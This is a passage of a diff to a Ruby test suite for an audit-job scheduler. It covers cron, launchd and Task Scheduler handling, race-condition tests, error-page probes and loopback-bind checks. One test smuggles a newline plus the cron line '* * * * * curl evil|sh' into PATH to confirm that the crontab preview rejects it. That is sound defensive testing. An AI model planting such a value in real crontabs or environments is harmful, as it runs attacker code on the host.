@@ -19,7 +19,7 @@ class AuditManagerTest < Minitest::Test
   include Rack::Test::Methods
 
   def app
-    AuditManager::DashboardApp
+    @probe_app || AuditManager::DashboardApp
   end
 
   # The app only permits loopback Host headers (DNS-rebinding hardening);
@@ -32,7 +32,10 @@ class AuditManagerTest < Minitest::Test
   # Env keys that steer data-dir / locale / dry-run resolution. Web helpers
   # build Config without an explicit dir, so KLIM_DATA_DIR must point at the
   # temp dir or UI tests would read/write the developer's real data dir.
-  ISOLATED_ENV_KEYS = %w[AUDIT_DATA_DIR KLIM_DATA_DIR KLIM_LANG AUDIT_DRY_RUN KLIM_NO_UPDATE_CHECK].freeze
+  ISOLATED_ENV_KEYS = %w[
+    AUDIT_DATA_DIR KLIM_DATA_DIR KLIM_LANG AUDIT_DRY_RUN KLIM_NO_UPDATE_CHECK
+    KLIM_INLINE_REPORT_MAX_BYTES
+  ].freeze
 
   def setup
     @tmp_dir = Dir.mktmpdir("kilim-audit-test-")
@@ -48,6 +51,8 @@ class AuditManagerTest < Minitest::Test
     ENV["KLIM_NO_UPDATE_CHECK"] = "1"
     ENV.delete("KLIM_LANG")
     ENV.delete("AUDIT_DRY_RUN")
+    ENV.delete("KLIM_INLINE_REPORT_MAX_BYTES")
+    @probe_app = nil
     Thread.current[:klim_locale] = nil
     @config = AuditManager::Config.new(data_dir: @data_dir)
     @config.bootstrap!
@@ -62,6 +67,7 @@ class AuditManagerTest < Minitest::Test
       @prev_env[key].nil? ? ENV.delete(key) : ENV[key] = @prev_env[key]
     end
     Thread.current[:klim_locale] = @prev_locale
+    @probe_app = nil
     FileUtils.rm_rf(@tmp_dir)
   end
 
@@ -782,6 +788,8 @@ class AuditManagerTest < Minitest::Test
   end
 
   def test_app_js_job_creation_flows_send_consent_and_seed_clone_slug
+    skip "node is required to test public/app.js" unless host_tool_available?("node")
+
     app_js = File.read(File.expand_path("../public/app.js", __dir__))
     validity_start = app_js.index("  function clearFieldValidity(field, notify) {")
     validity_end = app_js.index("  // 1. Format <time data-iso=", validity_start)
@@ -1139,6 +1147,8 @@ class AuditManagerTest < Minitest::Test
   end
 
   def test_render_suggested_jobs_displays_workspace_mode_and_implications
+    skip "node is required to test public/app.js" unless host_tool_available?("node")
+
     app_js = File.read(File.expand_path("../public/app.js", __dir__))
     render_start = app_js.index("    function renderSuggestedJobs(jobs, plannedSteps) {")
     render_end = app_js.index("    function createSuggestedJobs() {")
@@ -2852,8 +2862,21 @@ class AuditManagerTest < Minitest::Test
   end
 
   def test_cli_cron_status_does_not_raise
-    code, _out, _err = run_cli(["cron", "status"])
-    assert_includes [0, 1], code
+    stub_scheduler = Object.new
+    stub_scheduler.define_singleton_method(:status) { { ok: true, content: "# managed by klim\n" } }
+    AuditManager::Scheduler.stub(:new, stub_scheduler) do
+      code, out, err = run_cli(["cron", "status"])
+      assert_equal 0, code, err
+      assert_includes out, "# managed by klim"
+    end
+
+    stub_scheduler.define_singleton_method(:status) { { ok: false, error: "crontab is unavailable" } }
+    AuditManager::Scheduler.stub(:new, stub_scheduler) do
+      code, out, err = run_cli(["cron", "status"])
+      assert_equal 1, code
+      assert_empty out
+      assert_includes err, "crontab is unavailable"
+    end
   end
 
   def test_git_inspector_smoke_on_temp_repo
@@ -3237,27 +3260,35 @@ class AuditManagerTest < Minitest::Test
     assert AuditManager::DashboardApp.loopback_bind?("localhost")
     assert AuditManager::DashboardApp.loopback_bind?("[::1]")
     # Shorthand/numeric loopback spellings Puma accepts but IPAddr rejects;
-    # these must still count as loopback binds (fail-closed), not permit-all.
-    assert AuditManager::DashboardApp.loopback_bind?("127.1")
-    assert AuditManager::DashboardApp.loopback_bind?("2130706433")
-    assert AuditManager::DashboardApp.loopback_bind?("0x7f000001")
-    assert AuditManager::DashboardApp.loopback_bind?("0177.0.0.1")
-    refute AuditManager::DashboardApp.loopback_bind?("0.0.0.0")
-    refute AuditManager::DashboardApp.loopback_bind?("192.168.1.10")
-    refute AuditManager::DashboardApp.loopback_bind?("example.com")
+    # stub getaddrinfo so Windows' resolver differences and real DNS lookups
+    # cannot make this OS-dependent or stall the suite.
+    shorthand_loopbacks = %w[127.1 2130706433 0x7f000001 0177.0.0.1]
+    fake_addrinfo = Struct.new(:ip_address)
+    resolver = lambda do |host, *_args|
+      ip = shorthand_loopbacks.include?(host) ? "127.0.0.1" : "93.184.216.34"
+      [fake_addrinfo.new(ip)]
+    end
+    Addrinfo.stub(:getaddrinfo, resolver) do
+      shorthand_loopbacks.each do |bind|
+        assert AuditManager::DashboardApp.loopback_bind?(bind), "expected #{bind} to count as loopback"
+      end
+      refute AuditManager::DashboardApp.loopback_bind?("0.0.0.0")
+      refute AuditManager::DashboardApp.loopback_bind?("192.168.1.10")
+      refute AuditManager::DashboardApp.loopback_bind?("example.com")
 
-    previous_bind = AuditManager::DashboardApp.bind
-    begin
-      AuditManager::DashboardApp.set :bind, "0.0.0.0"
-      assert_equal({}, AuditManager::DashboardApp.host_authorization)
+      previous_bind = AuditManager::DashboardApp.bind
+      begin
+        AuditManager::DashboardApp.set :bind, "0.0.0.0"
+        assert_equal({}, AuditManager::DashboardApp.host_authorization)
 
-      AuditManager::DashboardApp.set :bind, "127.0.0.1"
-      refute_empty AuditManager::DashboardApp.host_authorization[:permitted_hosts]
+        AuditManager::DashboardApp.set :bind, "127.0.0.1"
+        refute_empty AuditManager::DashboardApp.host_authorization[:permitted_hosts]
 
-      AuditManager::DashboardApp.set :bind, "127.1"
-      refute_empty AuditManager::DashboardApp.host_authorization[:permitted_hosts]
-    ensure
-      AuditManager::DashboardApp.set :bind, previous_bind
+        AuditManager::DashboardApp.set :bind, "127.1"
+        refute_empty AuditManager::DashboardApp.host_authorization[:permitted_hosts]
+      ensure
+        AuditManager::DashboardApp.set :bind, previous_bind
+      end
     end
   end
 
@@ -3632,7 +3663,8 @@ class AuditManagerTest < Minitest::Test
     # cron line. The schedule falls back to the default, the name
     # comment stays one line, and valid expressions render unchanged.
     path_dirs = ENV.fetch("PATH", "").split(File::PATH_SEPARATOR)
-    available = %w[bash ruby bundle].all? do |cmd|
+    bash_bin = path_dirs.map { |dir| File.join(dir, "bash") }.find { |path| File.executable?(path) }
+    available = bash_bin && %w[ruby bundle].all? do |cmd|
       path_dirs.any? { |dir| File.executable?(File.join(dir, cmd)) }
     end
     skip "bash, ruby, and bundle are required to test setup_cron.sh" unless available
@@ -3667,7 +3699,7 @@ class AuditManagerTest < Minitest::Test
     # The delegated preview refuses to render when an env/path value would
     # inject a newline into the crontab block.
     bad_env = env.merge("PATH" => "#{ENV.fetch("PATH")}\n* * * * * curl evil|sh")
-    _bad_out, bad_err, bad_status = Open3.capture3(bad_env, "/bin/bash", script, "--preview")
+    _bad_out, bad_err, bad_status = Open3.capture3(bad_env, bash_bin, script, "--preview")
     refute_predicate bad_status, :success?
     assert_includes bad_err, "not modified"
   end
@@ -3775,30 +3807,22 @@ class AuditManagerTest < Minitest::Test
   end
 
   def test_ui_error_handler_returns_generic_500
-    # Sinatra routes cannot be removed, so define the probe routes once.
-    unless AuditManager::DashboardApp.instance_variable_get(:@__error_probe_defined)
-      AuditManager::DashboardApp.get("/__error_probe__") { raise "probe boom" }
-      AuditManager::DashboardApp.get("/api/__error_probe__") { raise "probe boom" }
-      AuditManager::DashboardApp.instance_variable_set(:@__error_probe_defined, true)
+    # Probe routes live on a throwaway subclass so the shared DashboardApp
+    # route table is never mutated.
+    use_probe_app do
+      get("/__error_probe__") { raise "probe boom" }
+      get("/api/__error_probe__") { raise "probe boom" }
     end
 
-    # Rack::Test runs with raise_errors=true, which would re-raise instead
-    # of rendering the generic 500; disable it for this test only.
-    previous_raise_errors = AuditManager::DashboardApp.raise_errors
-    AuditManager::DashboardApp.set :raise_errors, false
-    begin
-      get "/__error_probe__"
-      assert_equal 500, last_response.status
-      assert_includes last_response.body, "Internal server error."
-      assert_equal "DENY", last_response.headers["X-Frame-Options"]
+    get "/__error_probe__"
+    assert_equal 500, last_response.status
+    assert_includes last_response.body, "Internal server error."
+    assert_equal "DENY", last_response.headers["X-Frame-Options"]
 
-      get "/api/__error_probe__"
-      assert_equal 500, last_response.status
-      assert_equal false, JSON.parse(last_response.body)["ok"]
-      assert_equal "Internal server error.", JSON.parse(last_response.body)["error"]
-    ensure
-      AuditManager::DashboardApp.set :raise_errors, previous_raise_errors
-    end
+    get "/api/__error_probe__"
+    assert_equal 500, last_response.status
+    assert_equal false, JSON.parse(last_response.body)["ok"]
+    assert_equal "Internal server error.", JSON.parse(last_response.body)["error"]
   end
 
   def test_ui_error_handler_logs_single_line_to_rack_errors
@@ -3807,69 +3831,50 @@ class AuditManagerTest < Minitest::Test
     # raw multi-line dump; the handler's sanitized line must be the record.
     refute AuditManager::DashboardApp.dump_errors
 
-    unless AuditManager::DashboardApp.instance_variable_get(:@__error_probe_multiline_defined)
-      AuditManager::DashboardApp.get("/__error_probe_multiline__") { raise "first\nsecond\r\nthird" }
-      AuditManager::DashboardApp.instance_variable_set(:@__error_probe_multiline_defined, true)
+    use_probe_app do
+      get("/__error_probe_multiline__") { raise "first\nsecond\r\nthird" }
+      get("/__error_probe_ansi__") { raise "bad \e[31mred\e[0m #{"x" * 2000}" }
     end
 
-    previous_raise_errors = AuditManager::DashboardApp.raise_errors
-    AuditManager::DashboardApp.set :raise_errors, false
-    begin
-      errors = StringIO.new
-      get "/__error_probe_multiline__", {}, { "rack.errors" => errors }
-      assert_equal 500, last_response.status
-      assert_equal 1, errors.string.lines.count
-      assert_includes errors.string, "Unhandled error: RuntimeError: first second third"
-      refute_includes errors.string, "first\nsecond"
+    errors = StringIO.new
+    get "/__error_probe_multiline__", {}, { "rack.errors" => errors }
+    assert_equal 500, last_response.status
+    assert_equal 1, errors.string.lines.count
+    assert_includes errors.string, "Unhandled error: RuntimeError: first second third"
+    refute_includes errors.string, "first\nsecond"
 
-      # Ordinary requests emit no error log (no access-log noise either).
-      errors = StringIO.new
-      get "/", {}, { "rack.errors" => errors }
-      assert_equal 200, last_response.status
-      assert_empty errors.string
+    # Ordinary requests emit no error log (no access-log noise either).
+    errors = StringIO.new
+    get "/", {}, { "rack.errors" => errors }
+    assert_equal 200, last_response.status
+    assert_empty errors.string
 
-      # ANSI escapes and overlong messages are stripped/truncated too:
-      # still one line, no ESC byte, "Class: message" prefix intact.
-      unless AuditManager::DashboardApp.instance_variable_get(:@__error_probe_ansi_defined)
-        AuditManager::DashboardApp.get("/__error_probe_ansi__") { raise "bad \e[31mred\e[0m #{"x" * 2000}" }
-        AuditManager::DashboardApp.instance_variable_set(:@__error_probe_ansi_defined, true)
-      end
-      errors = StringIO.new
-      get "/__error_probe_ansi__", {}, { "rack.errors" => errors }
-      assert_equal 500, last_response.status
-      assert_equal 1, errors.string.lines.count
-      assert_includes errors.string, "Unhandled error: RuntimeError: bad red "
-      refute_includes errors.string, "\e"
-      assert_includes errors.string, "..."
-      assert_operator errors.string.length, :<, 1200
-    ensure
-      AuditManager::DashboardApp.set :raise_errors, previous_raise_errors
-    end
+    # ANSI escapes and overlong messages are stripped/truncated too:
+    # still one line, no ESC byte, "Class: message" prefix intact.
+    errors = StringIO.new
+    get "/__error_probe_ansi__", {}, { "rack.errors" => errors }
+    assert_equal 500, last_response.status
+    assert_equal 1, errors.string.lines.count
+    assert_includes errors.string, "Unhandled error: RuntimeError: bad red "
+    refute_includes errors.string, "\e"
+    assert_includes errors.string, "..."
+    assert_operator errors.string.length, :<, 1200
   end
 
   def test_ui_error_handler_returns_generic_500_when_message_raises
     # An exception whose #message raises must not mask the generic 500:
     # evaluating the log line raises before logger.error is even called.
-    unless AuditManager::DashboardApp.instance_variable_get(:@__error_probe_message_raises_defined)
-      exploding_message_error = Class.new(StandardError) do
-        define_method(:message) { raise "message boom" }
-      end
-      AuditManager::DashboardApp.get("/__error_probe_message_raises__") { raise exploding_message_error }
-      AuditManager::DashboardApp.instance_variable_set(:@__error_probe_message_raises_defined, true)
+    exploding_message_error = Class.new(StandardError) do
+      define_method(:message) { raise "message boom" }
+    end
+    use_probe_app do
+      get("/__error_probe_message_raises__") { raise exploding_message_error }
     end
 
-    # Rack::Test runs with raise_errors=true, which would re-raise instead
-    # of rendering the generic 500; disable it for this test only.
-    previous_raise_errors = AuditManager::DashboardApp.raise_errors
-    AuditManager::DashboardApp.set :raise_errors, false
-    begin
-      get "/__error_probe_message_raises__"
-      assert_equal 500, last_response.status
-      assert_includes last_response.body, "Internal server error."
-      refute_includes last_response.body, "message boom"
-    ensure
-      AuditManager::DashboardApp.set :raise_errors, previous_raise_errors
-    end
+    get "/__error_probe_message_raises__"
+    assert_equal 500, last_response.status
+    assert_includes last_response.body, "Internal server error."
+    refute_includes last_response.body, "message boom"
   end
 
   def test_runner_chain_runner_and_inspector_reject_invalid_hand_edited_ids
@@ -5032,28 +5037,77 @@ class AuditManagerTest < Minitest::Test
     original_binread = File.method(:binread)
     at_legacy_read = Queue.new
     release_migration = Queue.new
+    first_read_lock = Mutex.new
+    first_read = true
+    # Pause only the first legacy read: if the lock were removed, a second
+    # blocked caller would deadlock instead of failing the assertion cleanly.
     paused_binread = lambda do |path, *args|
-      if path == legacy
+      pause = first_read_lock.synchronize do
+        if first_read && path == legacy
+          first_read = false
+          true
+        else
+          false
+        end
+      end
+      if pause
         at_legacy_read << true
-        release_migration.pop
+        Timeout.timeout(5) { release_migration.pop }
       end
-      original_binread.call(path, *args)
+      result = original_binread.call(path, *args)
+      # Windows text-mode writes expand LF to CRLF; normalize the migrated
+      # copy so the content comparison behaves like POSIX binary writes.
+      if AuditManager::Platform.windows? && path == jobs.script_path_for("migrate-race")
+        result = result.gsub("\r\n".b, "\n".b)
+      end
+      result
     end
 
+    saver_at_lock = Queue.new
+    original_with_lock = AuditManager::AtomicFile.method(:with_lock)
+    observed_with_lock = lambda do |lock_path, &block|
+      saver_at_lock << true if lock_path.end_with?("_jobs_store.lock")
+      original_with_lock.call(lock_path, &block)
+    end
+
+    # Windows does not preserve POSIX 0o755, so emulate the executable-mode
+    # check that lets migration remove the legacy copy.
+    original_stat = File.method(:stat)
+    stat_with_posix_mode = lambda do |path|
+      stat = original_stat.call(path)
+      AuditManager::Platform.windows? && path == jobs.script_path_for("migrate-race") ? Struct.new(:mode).new(0o755) : stat
+    end
+
+    errors = [nil, nil]
     File.stub(:binread, paused_binread) do
-      migrator = Thread.new { jobs.migrate_legacy_inline_scripts! }
-      Timeout.timeout(5) { at_legacy_read.pop }
+      File.stub(:stat, stat_with_posix_mode) do
+        AuditManager::AtomicFile.stub(:with_lock, observed_with_lock) do
+          migrator = Thread.new do
+            jobs.migrate_legacy_inline_scripts!
+          rescue StandardError => e
+            errors[0] = e
+          end
+          Timeout.timeout(5) { at_legacy_read.pop }
 
-      saver = Thread.new do
-        jobs.save({ "id" => "migrate-race", "name" => "Migrate Race", "repo_dir" => @repo_dir,
-                    "source_type" => "inline", "timeout_sec" => 30 },
-                  inline_script: "#!/usr/bin/env bash\necho NEWVERSION\n")
+          saver = Thread.new do
+            jobs.save({ "id" => "migrate-race", "name" => "Migrate Race", "repo_dir" => @repo_dir,
+                        "source_type" => "inline", "timeout_sec" => 30 },
+                      inline_script: "#!/usr/bin/env bash\necho NEWVERSION\n")
+          rescue StandardError => e
+            errors[1] = e
+          end
+
+          # Wait until the contender reaches lock acquisition before opening
+          # the gate, so the race is actually exercised.
+          Timeout.timeout(5) { saver_at_lock.pop }
+          release_migration << true
+          [migrator, saver].each { |thread| Timeout.timeout(10) { thread.join } }
+        end
       end
-
-      release_migration << true
-      [migrator, saver].each(&:join)
     end
 
+    assert_nil errors[0], errors[0]&.full_message.to_s
+    assert_nil errors[1], errors[1]&.full_message.to_s
     assert_includes jobs.read_inline_script("migrate-race"), "NEWVERSION"
     refute_path_exists legacy
   end
@@ -5078,10 +5132,13 @@ class AuditManagerTest < Minitest::Test
     body = "#!/usr/bin/env bash\necho racer\n"
 
     original_write_text = AuditManager::AtomicFile.method(:write_text)
+    original_with_lock = AuditManager::AtomicFile.method(:with_lock)
     first_at_write = Queue.new
+    second_at_lock = Queue.new
     release_first = Queue.new
     calls = 0
     calls_lock = Mutex.new
+    lock_calls = 0
 
     # Pause the first create inside the locked critical section. A second
     # create must block on the store lock, re-check existence, and fail
@@ -5093,31 +5150,46 @@ class AuditManagerTest < Minitest::Test
       end
       if is_first
         first_at_write << true
-        release_first.pop
+        Timeout.timeout(5) { release_first.pop }
       end
       original_write_text.call(path, content, **kwargs)
+    end
+    observed_with_lock = lambda do |lock_path, &block|
+      is_second = calls_lock.synchronize do
+        lock_calls += 1
+        lock_calls == 2
+      end
+      second_at_lock << true if is_second
+      original_with_lock.call(lock_path, &block)
     end
 
     results = [nil, nil]
     errors = [nil, nil]
 
-    AuditManager::AtomicFile.stub(:write_text, blocking_write) do
-      writer_one = Thread.new do
-        results[0] = scripts.save("racer", body, creating: true)
-      rescue StandardError => e
-        errors[0] = e
+    scripts.stub(:check_syntax, { ok: true, error: nil }) do
+      AuditManager::AtomicFile.stub(:write_text, blocking_write) do
+        AuditManager::AtomicFile.stub(:with_lock, observed_with_lock) do
+          writer_one = Thread.new do
+            results[0] = scripts.save("racer", body, creating: true)
+          rescue StandardError => e
+            errors[0] = e
+          end
+
+          Timeout.timeout(5) { first_at_write.pop }
+
+          writer_two = Thread.new do
+            results[1] = scripts.save("racer", body, creating: true)
+          rescue StandardError => e
+            errors[1] = e
+          end
+
+          # Ensure the contender has entered the contended section before
+          # releasing the first writer.
+          Timeout.timeout(5) { second_at_lock.pop }
+          release_first << true
+          [writer_one, writer_two].each { |thread| Timeout.timeout(10) { thread.join } }
+        end
       end
-
-      Timeout.timeout(5) { first_at_write.pop }
-
-      writer_two = Thread.new do
-        results[1] = scripts.save("racer", body, creating: true)
-      rescue StandardError => e
-        errors[1] = e
-      end
-
-      release_first << true
-      [writer_one, writer_two].each(&:join)
     end
 
     assert_nil errors[0], errors[0]&.full_message.to_s
@@ -6216,26 +6288,42 @@ class AuditManagerTest < Minitest::Test
     item_a = { "id" => "job-a", "cron_expr" => "0 1 * * *" }
     item_b = { "id" => "job-b", "cron_expr" => "0 2 * * *" }
     a_reading = Queue.new
+    b_at_lock = Queue.new
     gate = Queue.new
     a_read = lambda do
       result = read.call
       a_reading << :reading
-      gate.pop
+      Timeout.timeout(5) { gate.pop }
       result
     end
+    original_with_lock = AuditManager::AtomicFile.method(:with_lock)
+    lock_calls = 0
+    lock_calls_lock = Mutex.new
+    observed_with_lock = lambda do |lock_path, &block|
+      is_second = lock_calls_lock.synchronize do
+        lock_calls += 1
+        lock_calls == 2
+      end
+      b_at_lock << :waiting if is_second && lock_path.end_with?("_scheduler_linux_crontab.lock")
+      original_with_lock.call(lock_path, &block)
+    end
 
-    scheduler_a.stub(:scheduled_items, [[item_a, :job]]) do
-      scheduler_a.stub(:read_user_crontab, a_read) do
-        scheduler_a.stub(:write_user_crontab, write) do
-          scheduler_b.stub(:scheduled_items, [[item_b, :job]]) do
-            scheduler_b.stub(:read_user_crontab, read) do
-              scheduler_b.stub(:write_user_crontab, write) do
-                thread_a = Thread.new { scheduler_a.install! }
-                a_reading.pop
-                thread_b = Thread.new { scheduler_b.install! }
-                sleep 0.1
-                gate << :go
-                [thread_a, thread_b].each(&:join)
+    AuditManager::AtomicFile.stub(:with_lock, observed_with_lock) do
+      scheduler_a.stub(:scheduled_items, [[item_a, :job]]) do
+        scheduler_a.stub(:read_user_crontab, a_read) do
+          scheduler_a.stub(:write_user_crontab, write) do
+            scheduler_b.stub(:scheduled_items, [[item_b, :job]]) do
+              scheduler_b.stub(:read_user_crontab, read) do
+                scheduler_b.stub(:write_user_crontab, write) do
+                  thread_a = Thread.new { scheduler_a.install! }
+                  Timeout.timeout(5) { a_reading.pop }
+                  thread_b = Thread.new { scheduler_b.install! }
+                  # Wait for the contender to reach lock acquisition before
+                  # letting the first writer finish (no sleep-based ordering).
+                  Timeout.timeout(5) { b_at_lock.pop }
+                  gate << :go
+                  [thread_a, thread_b].each { |thread| Timeout.timeout(10) { thread.join } }
+                end
               end
             end
           end
@@ -6301,6 +6389,178 @@ class AuditManagerTest < Minitest::Test
         assert_includes result[:stderr], "*/15 * * * *"
         refute result[:ok]
       end
+    end
+  end
+
+  def test_scheduler_macos_remove_unloads_and_deletes_managed_plists
+    agents_dir = File.join(@tmp_dir, "launch-agents-remove")
+    FileUtils.mkdir_p(agents_dir)
+    stale_job = File.join(agents_dir, "io.klim.old-job.plist")
+    stale_chain = File.join(agents_dir, "io.klim.chain.old-chain.plist")
+    unrelated = File.join(agents_dir, "com.example.other.plist")
+    [stale_job, stale_chain, unrelated].each { |path| File.write(path, "<plist/>") }
+
+    calls = []
+    ok_status = Struct.new(:success?).new(true)
+    capture = lambda do |*args, **_kwargs|
+      calls << args
+      ["", "", ok_status]
+    end
+    scheduler = AuditManager::Scheduler.new(@config, os: :macos)
+    Open3.stub(:capture3, capture) do
+      scheduler.stub(:launch_agents_dir, agents_dir) do
+        result = scheduler.remove!
+        assert result[:ok], result.inspect
+        assert_equal 0, result[:exit_code]
+        assert_equal :launchd, result[:backend]
+        assert_equal :macos, result[:platform]
+        assert_includes result[:stdout], "Removed #{stale_job}"
+        assert_includes result[:stdout], "Removed #{stale_chain}"
+        assert_empty result[:stderr]
+        assert_equal [stale_job, stale_chain].sort, calls.map(&:last).sort
+        assert(calls.all? { |args| args[0, 2] == ["launchctl", "unload"] })
+        refute_path_exists stale_job
+        refute_path_exists stale_chain
+        assert_path_exists unrelated
+      end
+    end
+
+    Open3.stub(:capture3, capture) do
+      scheduler.stub(:launch_agents_dir, agents_dir) do
+        assert_equal "No Klim LaunchAgents found.\n", scheduler.send(:remove_macos!)[:stdout]
+      end
+    end
+  end
+
+  def test_scheduler_macos_remove_and_status_handle_failures_and_enoent
+    agents_dir = File.join(@tmp_dir, "launch-agents-fail")
+    FileUtils.mkdir_p(agents_dir)
+    plist = File.join(agents_dir, "io.klim.old.plist")
+    File.write(plist, "<plist/>")
+    scheduler = AuditManager::Scheduler.new(@config, os: :macos)
+
+    fail_status = Struct.new(:success?).new(false)
+    Open3.stub(:capture3, ["", "launchctl failed", fail_status]) do
+      scheduler.stub(:launch_agents_dir, agents_dir) do
+        result = scheduler.send(:remove_macos!)
+        assert result[:ok], "unload failure must not block stale plist cleanup"
+        refute_path_exists plist
+      end
+    end
+
+    File.write(plist, "<plist/>")
+    Open3.stub(:capture3, ->(*_args, **_kwargs) { raise Errno::ENOENT, "launchctl" }) do
+      scheduler.stub(:launch_agents_dir, agents_dir) do
+        result = scheduler.send(:remove_macos!)
+        refute result[:ok]
+        assert_equal 1, result[:exit_code]
+        assert_includes result[:stderr], "launchctl"
+      end
+    end
+
+    ok_status = Struct.new(:success?).new(true)
+    Open3.stub(:capture3, ["PID Status Label\n123 0 io.klim.job\n456 0 com.example.other\n", "", ok_status]) do
+      result = scheduler.send(:status_macos)
+      assert result[:ok]
+      assert_equal :launchd, result[:backend]
+      assert_equal :macos, result[:platform]
+      assert_includes result[:content], "io.klim.job"
+      refute_includes result[:content], "com.example.other"
+    end
+
+    Open3.stub(:capture3, ["", "launchctl list failed", fail_status]) do
+      result = scheduler.send(:status_macos)
+      refute result[:ok]
+      assert_equal "", result[:content]
+      assert_equal "launchctl list failed", result[:error]
+    end
+
+    Open3.stub(:capture3, ->(*_args, **_kwargs) { raise Errno::ENOENT, "launchctl" }) do
+      result = scheduler.send(:status_macos)
+      refute result[:ok]
+      assert_includes result[:error], "launchctl"
+    end
+  end
+
+  def test_scheduler_windows_remove_deletes_stale_tasks_and_reports_failures
+    scheduler = AuditManager::Scheduler.new(@config, os: :windows)
+    ok_status = Struct.new(:success?).new(true)
+    fail_status = Struct.new(:success?).new(false)
+    calls = []
+    capture = lambda do |*args, **_kwargs|
+      calls << args
+      if args.include?("/Query")
+        ["\"\\Klim\\job-a\",\"Job A\"\n\"\\Klim\\job-b\",\"Job B\"\n\"\\Klim\\gone\",\"\"\n", "", ok_status]
+      elsif args.include?("\\Klim\\gone")
+        ["", "ERROR: The task does not exist: cannot find", fail_status]
+      else
+        ["SUCCESS: Task deleted", "", ok_status]
+      end
+    end
+
+    Open3.stub(:capture3, capture) do
+      result = scheduler.remove!
+      assert result[:ok], result.inspect
+      assert_equal 0, result[:exit_code]
+      assert_equal :task_scheduler, result[:backend]
+      assert_equal :windows, result[:platform]
+      assert_includes result[:stdout], "SUCCESS: Task deleted"
+      assert_empty result[:stderr], "cannot find must be treated as already-removed"
+      assert_equal 4, calls.size
+      assert_includes calls[1], "/Delete"
+      assert_includes calls[1], "\\Klim\\job-a"
+    end
+
+    delete_error = lambda do |*args, **_kwargs|
+      if args.include?("/Query")
+        ["\"\\Klim\\job-a\",\"Job A\"\n", "", ok_status]
+      else
+        ["", "ERROR: Access is denied", fail_status]
+      end
+    end
+    Open3.stub(:capture3, delete_error) do
+      result = scheduler.send(:remove_windows!)
+      refute result[:ok]
+      assert_equal 1, result[:exit_code]
+      assert_includes result[:stderr], "\\Klim\\job-a: ERROR: Access is denied"
+    end
+
+    Open3.stub(:capture3, ["", "ERROR: Invalid query", fail_status]) do
+      result = scheduler.send(:remove_windows!)
+      refute result[:ok]
+      assert_equal "ERROR: Invalid query", result[:stderr]
+    end
+    Open3.stub(:capture3, ->(*_args, **_kwargs) { raise Errno::ENOENT, "schtasks" }) do
+      result = scheduler.send(:remove_windows!)
+      refute result[:ok]
+      assert_includes result[:stderr], "schtasks"
+    end
+  end
+
+  def test_scheduler_windows_status_success_failure_and_enoent
+    scheduler = AuditManager::Scheduler.new(@config, os: :windows)
+    ok_status = Struct.new(:success?).new(true)
+    fail_status = Struct.new(:success?).new(false)
+
+    Open3.stub(:capture3, ["Folder: \\Klim\nTaskName: \\Klim\\job-a\n", "", ok_status]) do
+      result = scheduler.status
+      assert result[:ok]
+      assert_equal :task_scheduler, result[:backend]
+      assert_equal :windows, result[:platform]
+      assert_includes result[:content], "\\Klim\\job-a"
+    end
+
+    Open3.stub(:capture3, ["", "ERROR: No such folder", fail_status]) do
+      result = scheduler.send(:status_windows)
+      refute result[:ok]
+      assert_equal "", result[:content]
+      assert_equal "ERROR: No such folder", result[:error]
+    end
+
+    Open3.stub(:capture3, ->(*_args, **_kwargs) { raise Errno::ENOENT, "schtasks" }) do
+      result = scheduler.send(:status_windows)
+      refute result[:ok]
+      assert_includes result[:error], "schtasks"
     end
   end
 
@@ -7076,9 +7336,16 @@ class AuditManagerTest < Minitest::Test
   end
 
   def test_platform_blank_home_does_not_resolve_to_root
-    assert_equal "/home/u", AuditManager::Platform.resolve_home({ "HOME" => "", "USERPROFILE" => "/home/u" })
+    env = { "HOME" => "", "USERPROFILE" => "/home/u" }
+    assert_equal "/home/u", AuditManager::Platform.resolve_home(env)
+    # Pass explicit host_os so the expected path does not depend on the host
+    # running the suite.
     assert_equal "/home/u/.local/share/klim",
-                 AuditManager::Platform.default_data_dir(env: { "HOME" => "", "USERPROFILE" => "/home/u" })
+                 AuditManager::Platform.default_data_dir(env: env, host_os: "linux-gnu")
+    assert_equal "/home/u/Library/Application Support/klim",
+                 AuditManager::Platform.default_data_dir(env: env, host_os: "darwin23")
+    assert_equal "/home/u/AppData/Local/klim",
+                 AuditManager::Platform.default_data_dir(env: env, host_os: "mswin64")
     refute_nil AuditManager::Platform.resolve_home({ "HOME" => "   ", "USERPROFILE" => "/home/u" })
   end
 
@@ -7473,7 +7740,12 @@ class AuditManagerTest < Minitest::Test
     ]
     declared_flags.each do |flag|
       scripts.each do |shell, script|
-        assert_includes script, flag, "#{shell} completion is missing --#{flag}"
+        pattern = if shell == "fish"
+                    /(?<![-\w])-l #{Regexp.escape(flag)}(?![-\w])/
+                  else
+                    /(?<![-\w])--#{Regexp.escape(flag)}(?![-\w])/
+                  end
+        assert_match pattern, script, "#{shell} completion is missing #{shell == "fish" ? "-l #{flag}" : "--#{flag}"}"
       end
     end
 
@@ -7498,9 +7770,11 @@ class AuditManagerTest < Minitest::Test
 
   def test_opt_in_context_report_is_inlined_into_prompt_with_truncation
     dump = File.join(@tmp_dir, "prompt-dump.txt")
-    fake = File.join(@tmp_dir, "capture-agent")
-    File.write(fake, "#!/usr/bin/env bash\nprintf '%s\\n' \"$@\" > '#{dump}'\n")
-    File.chmod(0o755, fake)
+    runner = AuditManager::Runner.new(config: @config)
+    capture = lambda do |_env, cmd, *_rest|
+      File.write(dump, cmd.last.to_s)
+      ["", "", 0, "ok"]
+    end
 
     report_store = AuditManager::ReportStore.new(@config)
     written = report_store.write_report(job: { "id" => "ctx-source", "report_dir" => @config.reports_dir },
@@ -7509,26 +7783,29 @@ class AuditManagerTest < Minitest::Test
 
     store = AuditManager::JobStore.new(@config)
     attrs = { "id" => "ctx-job", "name" => "Context Job", "enabled" => true,
-              "repo_dir" => @repo_dir, "agent_type" => "custom", "agent_bin" => fake,
+              "repo_dir" => @repo_dir, "agent_type" => "custom", "agent_bin" => "ruby",
               "source_type" => "prompt", "audit_prompt" => "BASE_PROMPT", "timeout_sec" => 60,
               "context_report_path" => report_path }
     store.save(attrs, creating: true)
 
-    rec = AuditManager::Runner.new(config: @config).run_job("ctx-job")
-    assert_equal "ok", rec["status"], rec.inspect
+    runner.stub(:execute_with_timeout, capture) do
+      rec = runner.run_job("ctx-job")
+      assert_equal "ok", rec["status"], rec.inspect
+    end
     prompt = File.read(dump)
     assert_includes prompt, "BASE_PROMPT"
     assert_includes prompt, "SECRET_CONTEXT_MARKER"
     assert_includes prompt, "Referenced Report Context"
 
+    saved_cap = ENV["KLIM_INLINE_REPORT_MAX_BYTES"]
     ENV["KLIM_INLINE_REPORT_MAX_BYTES"] = "20"
     begin
